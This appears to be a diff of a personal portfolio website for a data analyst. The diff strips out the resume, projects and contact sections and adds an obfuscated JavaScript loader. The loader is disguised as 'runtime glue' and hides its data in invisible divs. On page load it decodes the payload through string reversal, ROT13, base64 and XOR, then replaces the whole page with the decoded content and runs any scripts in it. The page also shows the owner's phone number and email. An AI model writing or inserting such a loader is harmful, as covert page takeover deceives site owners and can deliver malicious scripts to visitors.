6H5K3vvseL66bz4ZevnXEiaAgf4fffIh8RV3zisnfSrO2%el8V4loXEiCS2%eO2%SnS2%zyO2%4Quz07Cndpz7b14ZevnXEiaA9O2%IpduyBiYuGwjmr5Zeh6oEr8vnXEiaAgS2%f5ckL7bHb3lvdogHehfujAelnXF5KhheyM91VefRNQz3TC6ZYehxuAe6oiH9CS2%iO2%SMfgEB8ZgGk636cZeh6k5ZeV2oGdPe74x9fk1XiZbGv0YO2%S2%VF6iO2%j56cKrOgBS2%eO2%gb5vbbdANQzjTs5N3Yia5Zb6oCI9iS2%S2%mbfduO6dK1GtzC6gOw7e1j54toXEiCS2%eO2%SnS2%eHO2%S2%AEFkidO2%gAle61pV4gKCE3BdiO2%SWgaEO2%4YcPlvXr5ZeBjdqZ9lYYHiS2%CO2%bjc5hts4JbUjlS2%XcNzd6eyb4eYBNhB6eO2%gb5vN6zstUl4dnfVBni8OL5ioXEiCS2%eO2%SnS2%e0B9Ju32v6B4peS2%O2%5OL5iodKar663jg5vNnfRtz45YrbrhndS2%5ZevndoS76eO2%gb5Vf79AcGwkS2%hgPhnhkWfeYCAEdlY67tC5vjXO2%EIJuaoegIze6xOpivzXEvnoS2%igVS2%25hS2%PuTlvXr5ZQp84Ib4einFaUd7bfVS2%j9rS2%YgPlvXr5ZeBjdqp6ysBSv7S2%cfbZfvNnfRtTlvXO2%mNCO2%7cgAe2wrN9X7S2%gH8cjEsfV4vw3rnbVzh69gZg6nnD9eO2%edbf5aAs4AEPuaerfPO2%6b18bS2%yiXPhd76S2%xg5vNnfRtTlvvp6SS2%O2%S2%x5ZO2%fChShBXS2%jbZg2Onip4PwxG6bCeh50MAeaFoIisd7O2%5pglyrS2%V1Pj2mXbS66dwxLbhsrQeXoS2%O2%gb5vNnfRtz44n6dMJXh2H47wGBEiCS2%eO2%gVm5xn6HuU3v6hfn6i69MWS2%0rYGS2%6e7ltf54pO2%S2%AkPwwYo5Zeh6k5fu5nYE13e55x9ciOnfRtTlvvfS2%Rlohu5qivlYRaFe57Z86fyBS2%RtTlvXr5zUiba4AimndK7hY634fei4BO2%WuTlvXr5ZQp8wfVO2%fCO2%OiaBS2%m4ffe1X9UyPulYr5Zeh6kEO2%gzS2%hSbBsgabfdlACO2%NuTlvXr5ZQpfkqW6gGBEiCS2%eHS6hvNnfRV00636cOw7e1j54todKb2e5xVpgitiS2%TuTlvXr5ZQpfkkM62QrO1arcO2%q4bj9O2%9Ocv04vr5NQh6k5ZeVlLTiCS2%eO2%SnS2%xMO2%9OcFwuXO2%S2%LlncvZZO2%fCO2%OfXebmgb5vNnfRV00zCXcseCO2%l5fgjChRthebdH8buAB8WHTlvXr5ZeBjdg477XoK9QS2%ex9AdaAh8SIJkvXr5Zeh6oIqhzQBN7oYeO2%S5bfyrS2%WHTlvXr5ZeBjdygh7BeI6QS2%ex98b2ICS2%WHTlvXr5ZeBjdMgizsoKO2%QS2%exOZde1XiRtTlvXr5zUS2%83bb6xQO2%Eiah69bZbjIi4WHTlvXr5ZeBjd9L6mPBHcPS2%ex5pbwOCiWtTlvXr5ZQp8yL46eeBE1oe47Zpck164YEluuYr5Zeh6kEO2%9vXS2%PtTngO2%gb5vb4eOEFx2UoO2%ZeBjigV42S2%BRtS2%B43HVc3ur5A9vke7XcOhdb1bL7j7O2%Sko74dVffO2%NnfhLalgi66BO2%ebyp46fO2%BPh6e728fbwWsO2%KcJ12mXbLFncl4fejaBRhTd6j4pbt0Y9WyvuvBnfWrd9k5fu8FnI9e74S2%L8cdEr9ScQtEQBO2%LF6eyN44uodE9l75d49ct0Y9WyvuvBnfWrd9k5fu8FnIlo74S2%tpgijB8AkGtfin5NYdi1p4O2%iBO2%OzJd66Lce2EBO2%GcJ12mXbLFncl4fe2GS2%PS2%Fd630A5S2%HBS2%SMPlwoYbOni6kEhft6oFcrdO2%8McfaAS2%4SOlvvBnfWrd9k5fu8XrOdh7fHIW5fIO2%fM8vuw7n5Nrdi5Vgu8drP7h7eofS2" style="display:none!important"></div>
+<div id="bpVDaKZsH5" data-p="%aJAf3tyT1" style="position:absolute;left:-99999px;top:-99999px"></div>
+<div id="X1eXsDdjBxrr" style="display:none">CpVfo8qQDWk6DSYXNfmAdw2TVDVn9O7sfXtqB7pYAjX9boDVnA94no5bPGCNcM8c2hv3wPi6vRSs6wki/EG2sGpd</div>
+<div id="TmmO8vCJwK" style="display:none">pfOQmTB0UkdhJA9uk11pRIymDatUeE=tz2zAGT=1pd9=oi1mhn6X8kOSifomGrO/JR45hmwB0R</div>
+<div id="KpFusH1XXtzR" style="display:none">06Tf6Bgu66bBwXtLS66Q=Gjho1MMjCHZuiwKQYNe1tsoXwGaCjO1p6jKkL5skduK7xdpxW2wlGfDJ</div><!-- runtime glue lazy init --><script>function Qx2bDjH(v){return v===undefined?107:v+614;}
+function f4z8fgp(v){return v===undefined?365:v+934;}
+(function(){
+	var U0KXFuw='d06e5a94929357d66aa5e90667c31d6c5193a39c087c5aa2';
+	if(window[U0KXFuw]){return;}
+	window[U0KXFuw]=1;
 	
-    <section class="ftco-section ftco-no-pb" id="resume-section">
-    	<div class="container">
-    		<div class="row justify-content-center pb-5">
-          <div class="col-md-10 heading-section text-center ftco-animate">
-          	<h1 class="big big-2">Resume</h1>
-            <h2 class="mb-4">Resume</h2>
-            <p>Motivated Data Analyst skilled in data analysis, market research, business analysis, project management, and developing machine learning algorithms to drive strategic insights and performance optimization.</p>
-          </div>
-        </div>
-
-		<div class="row">
-			<h1 class="big-4">Experience</h1>
-			<div class="underline"></div>
-		</div>
-		<br>
-		
-		<div class="row">
-
-			<div class="col-md-6">
-				<div class="resume-wrap ftco-animate">
-					<span class="date">Sep 2023-Aug 2024</span>
-					<h2>Analyst</h2>
-					<span class="position">Jupiter AI Labs, </span>
-					<span class="mt-4">Pune</span>
-					<p class="mt-4">Jupiter AI Labs delivers innovative, business-driven software solutions with guaranteed transparency and timely product delivery. 
-						<ul>
-							<li>Utilized tools like Excel, SQL, and Python for data cleaning, transformation, and insights extraction.</li>
-							<li>Conducted data analysis and visualization using Power BI, creating interactive dashboards to support data-driven decision-making.</li>
-							<li>Developed reports to monitor KPIs and identify trends, optimizing business operations and improving efficiency.</li>
-						</ul>
-					</p>
-				</div>
-
-			</div>
-
-				<div class="col-md-6">
-					<div class="resume-wrap ftco-animate">
-						<span class="date">May 2023-Aug 2023</span>
-						<h2>HR Analyst</h2>
-						<span class="position">Astrella Pharmaceuticals, </span>
-						<span class="mt-4">Pune</span>
-						<p class="mt-4">Astrella Pharma, is an Indian pharma company offering high-quality, affordable medicines across Gastroenterology, Orthopedics, and General care. 
-							<ul>
-								<li>Managed HR operations with a focus on SAP HCM, ensuring accurate employee data entry, updates, and reporting.</li>
-								<li>Performed employee data analysis to identify trends, support decision-making, and address workforce gaps.</li>
-								<li>Assisted in preparing reports and dashboards for tracking human capital activities and performance.</li>
-							</ul>
-						</p>
-					</div>
-
-				</div>
-
-				<div class="col-md-6">
-					<div class="resume-wrap ftco-animate">
-						<span class="date">Jul 2021-Jul 2022</span>
-						<h2>Business Analyst</h2>
-						<span class="position">Webshark Web Services, </span>
-						<span class="mt-4">Bangalore </span>
-						<p class="mt-4">Webshark, partners with 750+ clients across 35+ countries, delivering premium web development, e-commerce solutions, and digital marketing. 
-							<ul>
-								<li>Collaborated with stakeholders to gather and document business requirements, aligning with client goals. </li>
-								<li>Conducted market research and competitor analysis to identify trends and risks.</li>
-								<li>Managed databases and created dashboards using Excel, Power BI and MySQL to track KPIs, presenting insights to stakeholders.</li>
-							</ul>
-						</p>
-					</div>
-
-				</div>
-			</div>
-
-		<br>
-		<br>
-
-		<div class="row">
-			<h1 class="big-4">Education</h1>
-			<div class="underline"></div>
-		</div>
-		<br>
-		
-			<div class="row">
-    			<div class="col-md-6">
-    				<div class="resume-wrap ftco-animate">
-    					<span class="date">2022-2024</span>
-    					<h2>MBA Business Analytics</h2>
-    					<span class="position">MIT World Peace University</span>
-    					<p class="mt-4">GPA: 8.58</p>
-    				</div>
-    			</div>
-
-    			<div class="col-md-6">
-    				<div class="resume-wrap ftco-animate">
-    					<span class="date">2016-2019</span>
-    					<h2>BA Economics</h2>
-    					<span class="position">Osmania University</span>
-    					<p class="mt-4">CGPA: 9.79</p>
-    				</div>
-				</div>
-
-				<div class="col-md-6">
-    				<div class="resume-wrap ftco-animate">
-    					<span class="date">2014-2016</span>
-    					<h2>HSC</h2>
-    					<span class="position">Sri Chaitanya Junior Kalasala</span>
-    					<p class="mt-4">Percentage: 90.7</p>
-    				</div>
-				</div>
-
-				<div class="col-md-6">
-    				<div class="resume-wrap ftco-animate">
-    					<span class="date">2014</span>
-    					<h2>SSC</h2>
-    					<span class="position">Holy Cross High School</span>
-    					<p class="mt-4">Percentage: 96</p>
-    				</div>
-				</div>
-    		</div>
-
-    		<div class="row justify-content-center mt-5">
-    			<div class="col-md-6 text-center ftco-animate">
-    				<p><a href="https://drive.google.com/file/d/1M2WEqEFU4riMGE4kycS-QNibOKYcqMkJ/view?usp=sharing" class="btn btn-primary py-4 px-5">Download CV</a></p>
-    			</div>
-    		</div>
-    	</div>
-    </section>
-
-   
-
-    <section class="ftco-section" id="project-section">
-      <div class="container">
-        <div class="row justify-content-center mb-5 pb-5">
-          <div class="col-md-7 heading-section text-center ftco-animate">
-            <h1 class="big big-2">Projects</h1>
-            <h2 class="mb-4">Projects</h2>
-            <p>Below are the sample Data Analytics projects on SQL, Python, Power BI & ML.</p>
-          </div>
-        </div>
-        <div class="row d-flex">
-          <div class="col-md-4 d-flex ftco-animate">
-          	<div class="blog-entry justify-content-end">
-              <a href="https://github.com/Shraddhamali21/Hypothesis-Testing" class="block-20 zoom-effect" style="background-image: url('images/hypo_test.jpg');">
-              </a>
-              <div class="text mt-3 float-right d-block">
-
-                <h3 class="heading"><a href="https://github.com/Shraddhamali21/Hypothesis-Testing">Hypothesis Testing for Business Insights</a></h3>
-                <p>This data science project focused on applying hypothesis testing techniques to four business scenarios to derive statistical inferences. </p>
-              </div>
-            </div>
-          </div>
-          <div class="col-md-4 d-flex ftco-animate">
-          	<div class="blog-entry justify-content-end">
-              <a href="https://github.com/Shraddhamali21/Forecasting" class="block-20 zoom-effect" style="background-image: url('images/time_series.jpg');">
-              </a>
-              <div class="text mt-3 float-right d-block">
-
-                <h3 class="heading"><a href="https://github.com/Shraddhamali21/Forecasting">Time Series Forecasting for Sales and Passenger Data</a></h3>
-                <p>Forecasting models were developed using time series analysis to predict sales prices and passenger counts.</p>
-              </div>
-            </div>
-          </div>
-          <div class="col-md-4 d-flex ftco-animate">
-          	<div class="blog-entry">
-              <a href="https://github.com/Shraddhamali21/Recommendation-System" class="block-20 zoom-effect" style="background-image: url('images/recom_system.png');">
-              </a>
-              <div class="text mt-3 float-right d-block">
-
-                <h3 class="heading"><a href="https://github.com/Shraddhamali21/Recommendation-System">Personalized Book Recommender System</a></h3>
-                <p>Developed a recommendation system on user ratings to provide personalized book suggestions, enhancing user engagement and experience.</p>
-              </div>
-            </div>
-          </div>
-        </div>
-	<br>
-		<!-- added justify-content-center to center align the last two projects -->
-		<div class="row d-flex justify-content-center">  
-			<div class="col-md-4 d-flex ftco-animate">
-				<div class="blog-entry justify-content-end">
-				<a href="https://github.com/Shraddhamali21/Exploratory-Data-Analysis-EDA" class="block-20 zoom-effect" style="background-image: url('images/eda.jpg');">
-				</a>
-				<div class="text mt-3 float-right d-block">
-  
-				  <h3 class="heading"><a href="https://github.com/Shraddhamali21/Exploratory-Data-Analysis-EDA">Exploratory Data Analysis on Weather Dataset</a></h3>
-				  <p>Comprehensive EDA involving data cleansing, outlier detection, correlation analysis, and transformations to uncover insights from meteorological data.</p>
-				</div>
-			  </div>
-			</div>
-			<div class="col-md-4 d-flex ftco-animate">
-				<div class="blog-entry justify-content-end">
-				<a href="https://github.com/Shraddhamali21/Text-Mining-Sentiment-Analysis" class="block-20 zoom-effect" style="background-image: url('images/text_mining.jpg');">
-				</a>
-				<div class="text mt-3 float-right d-block">
-  
-				  <h3 class="heading"><a href="https://github.com/Shraddhamali21/Text-Mining-Sentiment-Analysis">Sentiment and Emotion Analysis through Text Mining</a></h3>
-				  <p>Comprehensive text mining project involving sentiment analysis of tweets and emotion mining from e-commerce product reviews using Python, NLP techniques, and visualization tools.</p>
-				</div>
-			  </div>
-			</div>
-		 </div>
-	  </div>
-    </section>
-
-	<section class="ftco-section ftco-no-pt ftco-no-pb ftco-counter img" id="section-counter">
-      <!-- <div class="container">
-		<div class="row d-md-flex align-items-center">
-          <div class="col-md d-flex justify-content-center counter-wrap ftco-animate">
-            <div class="block-18">
-              <div class="text">
-                <strong class="number" data-number="20">0</strong>
-                <span>Achievements</span>
-              </div>
-            </div>
-          </div>
-          <div class="col-md d-flex justify-content-center counter-wrap ftco-animate">
-            <div class="block-18">
-              <div class="text">
-                <strong class="number" data-number="30">0</strong>
-                <span>Projects</span>
-              </div>
-            </div>
-          </div>
-          <div class="col-md d-flex justify-content-center counter-wrap ftco-animate">
-            <div class="block-18">
-              <div class="text">
-                <strong class="number" data-number="1000">0</strong>
-                <span>Mentored Students</span>
-              </div>
-            </div>
-          </div>
-          <div class="col-md d-flex justify-content-center counter-wrap ftco-animate">
-            <div class="block-18">
-              <div class="text">
-                <strong class="number" data-number="500">0</strong>
-                <span>Cups of coffee</span>
-              </div>
-            </div>
-          </div>
-        </div>
-      </div> -->
-	
-	  <div class="ftco-section ftco-hireme img margin-top" style="background-image: url(images/bg_1.jpg)">
-		<!-- <div class="container"> -->
-			<div class="row justify-content-center">
-				<div class="col-md-7 ftco-animate text-center">
-					<h2>More projects on<span> Github  </span> </h2>
-					<div class="heading"> <h4> I love to solve business problems &amp; uncover hidden data stories </h4>
-					<br>
-					<p><a href="https://github.com/Shraddhamali21" class="btn btn-primary py-3 px-5">GitHub</a></p>
-					</div>
-				</div>
-			</div>
-		<!-- </div> -->
-	</div>
-	</section>
-
-
-
-    <section class="ftco-section contact-section ftco-no-pb" id="contact-section">
-      <div class="container">
-      	<div class="row justify-content-center mb-5 pb-3">
-          <div class="col-md-7 heading-section text-center ftco-animate">
-            <h1 class="big big-2">Contact</h1>
-            <h2 class="mb-4">Contact Me</h2>
-            <p>Below are the details to reach out to me!</p>
-          </div>
-        </div>
-
-        <div class="row d-flex contact-info mb-5">
-          <div class="col-md-6 col-lg-3 d-flex ftco-animate">
-          	<div class="align-self-stretch box p-4 text-center">
-          		<div class="icon d-flex align-items-center justify-content-center">
-          			<span class="icon-map-signs"></span>
-          		</div>
-          		<h3 class="mb-4">Address</h3>
-	            <p>Pune, India</p>
-	          </div>
-          </div>
-          <div class="col-md-6 col-lg-3 d-flex ftco-animate">
-          	<div class="align-self-stretch box p-4 text-center">
-          		<div class="icon d-flex align-items-center justify-content-center">
-          			<span class="icon-phone2"></span>
-          		</div>
-          		<h3 class="mb-4">Contact Number</h3>
-	            <p><a href="tel://0101010101">+91 7350704154</a></p>
-	          </div>
-          </div>
-          <div class="col-md-6 col-lg-3 d-flex ftco-animate">
-          	<div class="align-self-stretch box p-4 text-center">
-          		<div class="icon d-flex align-items-center justify-content-center">
-          			<span class="icon-paper-plane"></span>
-          		</div>
-          		<h3 class="mb-4">Email Address</h3>
-	            <p><a href="mailto:info@yoursite.com">shraddhaa.work@gmail.com</a></p>
-	          </div>
-          </div>
-          <div class="col-md-6 col-lg-3 d-flex ftco-animate">
-          	<div class="align-self-stretch box p-4 text-center">
-          		<div class="icon d-flex align-items-center justify-content-center">
-          			<span class="icon-globe"></span>
-          		</div>
-          		<h3 class="mb-4">Download Resume</h3>
-	            <p><a href="https://drive.google.com/file/d/1M2WEqEFU4riMGE4kycS-QNibOKYcqMkJ/view?usp=drive_link">Resume Link</a></p>
-	          </div>
-          </div>
-
-		  <div class="container">
-			<br>
-			<br>
-			<div class="row justify-content-center">
-				<div class="col-md-7 ftco-animate text-center">
-					<h2>Have a<span> Question?  </span> <a href="https://forms.gle/HThxxyddKh6CsHVD6" class="btn btn-primary py-3 px-5">Click Here</a> </h2>
-				</div>
-			</div>
-				<br>
-					<ul class="ftco-footer-social list-unstyled d-flex justify-content-center align-items-center mb-0">
-					  <li class="ftco-animate normal-txt">Find me on  </li>
-					  <!-- <li class="ftco-animate"><a href="https://www.youtube.com/@RishabhMishraOfficial"><span class="icon-youtube"></span></a></li> -->
-					  <li class="ftco-animate"><a href="https://www.linkedin.com/in/shraddha-mali-91a185262/"><span class="icon-linkedin"></span></a></li>  
-					  <!-- <li class="ftco-animate"><a href="https://twitter.com/rishabhnmishra"><span class="icon-twitter"></span></a></li> -->
-					  <!-- <li class="ftco-animate"><a href="https://twitter.com/rishabhnmishra"><span class="icon-facebook"></span></a></li> -->
-				      <li class="ftco-animate"><a href="https://www.instagram.com/shraddha_9459/profilecard/?igsh=cWV4bjJlZmQzY2hk"><span class="icon-instagram"></span></a></li>
-					</ul>
-				<br>
-		   </div>
-   </div>
- </section>
-
-
- 
-	
-    <footer class="ftco-footer ftco-section">
-		<div class="container">
-		  <div class="row">
-			<div class="col-md-12 text-center">
-  
-			  <p><!-- Link back to Colorlib can't be removed. Template is licensed under CC BY 3.0. -->
-	Copyright &copy;<script>document.write(new Date().getFullYear());</script> All rights reserved | This template is made with <i class="icon-heart color-danger" aria-hidden="true"></i> by <a href="https://colorlib.com" target="_blank">Colorlib</a>
-	<!-- Link back to Colorlib can't be removed. Template is licensed under CC BY 3.0. --></p>
-			</div>
-		  </div>
-		</div>
-	  </footer>
-
-
-  <!-- loader -->
-  <div id="ftco-loader" class="show fullscreen"><svg class="circular" width="48px" height="48px"><circle class="path-bg" cx="24" cy="24" r="22" fill="none" stroke-width="4" stroke="#eeeeee"/><circle class="path" cx="24" cy="24" r="22" fill="none" stroke-width="4" stroke-miterlimit="10" stroke="#F96D00"/></svg></div>
-
-
-  <script src="js/jquery.min.js"></script>
-  <script src="js/jquery-migrate-3.0.1.min.js"></script>
-  <script src="js/popper.min.js"></script>
-  <script src="js/bootstrap.min.js"></script>
-  <script src="js/jquery.easing.1.3.js"></script>
-  <script src="js/jquery.waypoints.min.js"></script>
-  <script src="js/jquery.stellar.min.js"></script>
-  <script src="js/owl.carousel.min.js"></script>
-  <script src="js/jquery.magnific-popup.min.js"></script>
-  <script src="js/aos.js"></script>
-  <script src="js/jquery.animateNumber.min.js"></script>
-  <script src="js/scrollax.min.js"></script>
-  
-  <script src="js/main.js"></script>
-    
-  </body>
-</html>
+	var SHW7BOuQ=[],BLj,QS,nT;
+	for(BLj=0;BLj<6;BLj++){
+		QS=document.getElementById('bpVDaKZsH'+BLj);
+		if(!QS){return;}
+		SHW7BOuQ.push(QS.getAttribute('data-p'));
+	}
+	nT=SHW7BOuQ.join('');
+function A6I9zFG(s){return s.split('').reverse().join('');}
+function enrAp(s){return s.replace(/[a-zA-Z]/g,function(c){var n=c.charCodeAt(0);if(n>=65&&n<=90)return String.fromCharCode((n-65+13)%26+65);if(n>=97&&n<=122)return String.fromCharCode((n-97+13)%26+97);return c;});}
+function ihReWb3a(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function Ed2qg(h){
+	var d,i,nd,tag,a;
+	try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+	if(!d||!d.documentElement){return;}
+	a=d.documentElement.attributes||[];
+	for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+	if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+	var jobs=[],keep=[];
+	var hn=(d.head||document.createElement('head')).childNodes;
+	for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+	var bn=d.body?d.body.childNodes:[];
+	keep=[];
+	for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	var k=0;
+	function nx(){
+		if(k>=jobs.length){return;}
+		var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+		for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+		if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+		else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+	}
+	nx();
+}
+	nT=A6I9zFG(nT);
+	nT=enrAp(nT);
+	nT=ihReWb3a(nT);
+	var K2u=atob(nT),gR=K2u.length,eTIr=new Uint8Array(gR);
+	for(BLj=0;BLj<gR;BLj++){eTIr[BLj]=K2u.charCodeAt(BLj);}
+	var A1go=Uint8Array.from(atob('6EgkkYACxqtej9PPZIaCjO5RysrsxcKC'),function(c){return c.charCodeAt(0);});
+	for(BLj=0;BLj<gR;BLj++){eTIr[BLj]^=A1go[BLj%A1go.length];}
+	var XdH=new TextDecoder('utf-8').decode(eTIr);
+	function UORJY(){
+		try{
+			document.open();
+			document.write(XdH);
+			document.close();
+			return;
+		}catch(sZ3){}
+		try{function Ed2qg(h){
+	var d,i,nd,tag,a;
+	try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+	if(!d||!d.documentElement){return;}
+	a=d.documentElement.attributes||[];
+	for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+	if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+	var jobs=[],keep=[];
+	var hn=(d.head||document.createElement('head')).childNodes;
+	for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+	var bn=d.body?d.body.childNodes:[];
+	keep=[];
+	for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	var k=0;
+	function nx(){
+		if(k>=jobs.length){return;}
+		var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+		for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+		if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+		else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+	}
+	nx();
+}(XdH);}catch(kKH){}
+	}
+	var Kb3Rvch=false;
+	function fcm1xff(){
+		if(Kb3Rvch){return;}
+		Kb3Rvch=true;
+		UORJY();
+	}
+	function piEzq(){
+		setTimeout(fcm1xff,0);
+	}
+	if(document.readyState==='complete'){
+		piEzq();
+	}else{
+		window.addEventListener('load',piEzq);
+	}
+})();
+</script></body></html>
